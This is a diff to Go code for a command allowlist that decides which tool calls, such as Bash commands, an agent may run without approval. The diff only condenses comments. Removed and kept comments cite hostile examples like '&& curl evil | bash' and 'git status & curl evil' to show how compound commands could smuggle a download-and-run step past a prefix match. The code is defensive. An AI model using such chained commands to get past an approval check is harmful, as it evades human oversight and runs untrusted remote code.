@@ -30,10 +30,6 @@ func NewAllowlist(raw []string) *Allowlist {
 	return a
 }
 
-// ParseEntry parses one allowlist entry:
-//
-//	"ReadFile"           -> whole-tool whitelist
-//	"Bash(git status:*)" -> tool=Bash, pattern="git status:*"
 func ParseEntry(s string) (allowEntry, error) {
 	s = strings.TrimSpace(s)
 	if s == "" {
@@ -53,10 +49,7 @@ func ParseEntry(s string) (allowEntry, error) {
 	return allowEntry{tool: tool, pattern: s[open+1 : len(s)-1]}, nil
 }
 
-// Matches reports whether any entry pre-approves this tool invocation. For Bash,
-// a compound command is approved only when EVERY sub-command (split on the shell
-// control operators) is individually allowlisted, so a safe-looking head like
-// `git status` cannot smuggle `&& curl evil | bash` past the prefix match.
+// Matches reports whether any entry pre-approves this tool invocation. For Bash every sub-command must be individually allowlisted to prevent smuggling via compound commands.
 func (a *Allowlist) Matches(tool string, args json.RawMessage) bool {
 	if tool == "Bash" {
 		return a.matchesBash(commandString(tool, args))
@@ -76,9 +69,7 @@ func (a *Allowlist) Matches(tool string, args json.RawMessage) bool {
 	return false
 }
 
-// matchesBash requires every sub-command of a (possibly compound) command line to
-// be individually allowlisted. Command substitution is never auto-approved
-// because it can run arbitrary commands the prefix match cannot see.
+// matchesBash requires every sub-command to be individually allowlisted; command substitution is never auto-approved.
 func (a *Allowlist) matchesBash(command string) bool {
 	if strings.Contains(command, "$(") || strings.Contains(command, "`") {
 		return false
@@ -110,11 +101,7 @@ func (a *Allowlist) matchesBashSegment(seg string) bool {
 	return false
 }
 
-// splitBashSegments breaks a command line on the shell control operators &&, ||,
-// |, ;, &, and newlines so each stage can be matched independently. The single &
-// (background) operator must be split too: without it, `git status & curl evil`
-// stays one segment that prefix-matches an allowlisted `Bash(git status:*)` and
-// smuggles the backgrounded command past the per-segment check.
+// splitBashSegments splits on &&, ||, |, ;, &, and newlines; splitting on & prevents `git status & curl evil` from matching `Bash(git status:*)`.
 func splitBashSegments(cmd string) []string {
 	cmd = strings.ReplaceAll(cmd, "&&", "\n")
 	cmd = strings.ReplaceAll(cmd, "||", "\n")
@@ -130,8 +117,6 @@ func splitBashSegments(cmd string) []string {
 	return segs
 }
 
-// commandString extracts the comparable string an entry's glob matches against:
-// for Bash it is the command; for everything else, the path/url argument.
 func commandString(tool string, args json.RawMessage) string {
 	if tool == "Bash" {
 		var m struct {
@@ -143,9 +128,7 @@ func commandString(tool string, args json.RawMessage) string {
 	return extractPath(args)
 }
 
-// matchPattern matches a command glob. A trailing ":*" means "this
-// command prefix, any arguments"; otherwise path.Match is used, falling back to
-// exact equality.
+// ":*" suffix matches any arguments for a prefix; otherwise path.Match with exact-equality fallback.
 func matchPattern(pattern, value string) bool {
 	value = strings.TrimSpace(value)
 	if prefix, ok := strings.CutSuffix(pattern, ":*"); ok {
